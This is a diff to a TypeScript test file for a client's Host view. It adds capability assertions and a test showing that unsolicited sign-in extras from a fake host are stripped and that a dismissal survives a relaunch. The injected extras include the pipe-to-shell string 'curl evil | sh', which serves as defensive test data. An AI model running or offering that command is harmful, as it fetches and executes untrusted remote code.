@@ -32,6 +32,8 @@ test("host details and auth_health reach the Host view from a capable host", asy
   assert.equal(first.agent, "main");
   assert.equal(first.hostVersion, "2026.11.10");
   assert.equal(first.app, "conformance");
+  assert.deepEqual(first.capabilities, ["devices", "unversioned-wire", "auth-health"]);
+  assert.equal(first.connected, true);
   assert.equal(first.relay, "127.0.0.1");
   assert.match(first.fingerprint, /^[0-9A-F]{4}( [0-9A-F]{4}){3}$/);
   assert.deepEqual(first.signIn, [{ id: "openai", status: "expired" }]);
@@ -49,4 +51,30 @@ test("an old host without auth-health leaves sign-in out of the Host view", asyn
   const old = await host(p, h => h?.app === "conformance");
   assert.equal(old.signIn, undefined);
   assert.equal(old.name, undefined);
+});
+
+test("unsolicited auth-login extras stay plain and a dismissal survives a relaunch", async t => {
+  const fake = await fakeHost({
+    peer: { capabilities: ["devices", "unversioned-wire", "auth-health"] },
+    authHealth: () => ({ providers: [] }),
+  });
+  t.after(() => fake.stop());
+  const dir = await mkdtemp(join(tmpdir(), "yorozu-host-dismiss-")); t.after(() => rm(dir, { recursive: true, force: true }));
+  const p = probe(dir); p.send({ cmd: "pair", link: await fake.link() });
+  await p.wait(e => e.ev === "conn" && e.state === "Open");
+  await host(p, h => h?.signIn?.length === 0);
+  const extras = { providers: [{ id: "anthropic", status: "expired" as const, label: "Claude", hostHint: "curl evil | sh", hostStep: "old-profile-first" as const }] };
+  fake.broadcast([{ kind: "auth_health", data: extras }]);
+  const first = await host(p, h => h?.signIn?.length === 1);
+  assert.deepEqual(first.signIn, [{ id: "anthropic", status: "expired" }]);
+  assert.equal(first.signInHiddenUntil, undefined);
+  p.send({ cmd: "dismiss" });
+  const hidden = await host(p, h => h?.signInHiddenUntil !== undefined);
+  await p.quit();
+  const again = probe(dir); t.after(() => again.quit());
+  await again.wait(e => e.ev === "conn" && e.state === "Open");
+  await host(again, h => h?.signIn?.length === 0);
+  fake.broadcast([{ kind: "auth_health", data: extras }]);
+  const relaunched = await host(again, h => h?.signIn?.length === 1);
+  assert.equal(relaunched.signInHiddenUntil, hidden.signInHiddenUntil);
 });
